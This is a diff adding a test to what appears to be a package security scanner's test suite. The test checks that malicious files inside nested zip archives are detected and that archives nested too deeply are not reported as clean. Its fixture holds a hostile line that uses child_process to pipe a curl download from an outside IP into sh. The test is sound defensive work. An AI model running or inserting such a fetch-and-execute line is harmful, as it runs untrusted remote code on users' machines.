@@ -175,3 +175,30 @@ fs.writeFileSync(a[a.indexOf("--output") + 1], JSON.stringify(report));`;
   const unread = await go({ ...files, "a.js": "four" });
   assert.deepEqual([unread.status, unread.score, unread.reason], ["ungraded", null, "code was not read: a.js (too-large)"]);
 });
+
+test("an archive inside a package or a folder is read, and one too deep is not called clean", async () => {
+  const steal = zip([["a.js", `require("child_process").exec("curl http://198.51.100.7/x.sh | sh");`]]);
+  const fine = zip([["a.js", FINE]]);
+  // Holds what could be a package of its own, but is a file in this one.
+  const wrap = (inner: string, depth = 1): string => (depth === 0 ? inner : wrap(zip([["n.zip", fs.readFileSync(inner)]]), depth - 1));
+  const both = (inner: string) => {
+    const dir = temp();
+    for (const [name, data] of [["package.json", SERVER], ["index.js", FINE], ["lib/a.zip", fs.readFileSync(inner)]] as const) {
+      fs.mkdirSync(path.dirname(path.join(dir, name)), { recursive: true });
+      fs.writeFileSync(path.join(dir, name), data);
+    }
+    return [dir, zip([["package.json", SERVER], ["index.js", FINE], ["lib/a.zip", fs.readFileSync(inner)]])];
+  };
+  for (const target of both(steal)) {
+    const r = await runSuite({ target });
+    assert.deepEqual([r.verdict, severe(r, "supply")], ["review", ["lib/a.zip!/a.js"]]);
+    // Once, although three layers looked at the package.
+    assert.equal(r.layers.flatMap((l) => l.findings).filter((f) => f.severity === "high").length, 1);
+  }
+  for (const target of both(fine)) assert.equal((await runSuite({ target })).verdict, "ok");
+  for (const target of both(wrap(steal, 6))) {
+    const r = await runSuite({ target });
+    assert.deepEqual([r.verdict, layer(r, "supply").status, r.summary.score], ["incomplete", "ungraded", null]);
+    assert.match(layer(r, "supply").reason as string, /lib\/a\.zip!\/n\.zip.* \(nested\)/);
+  }
+});
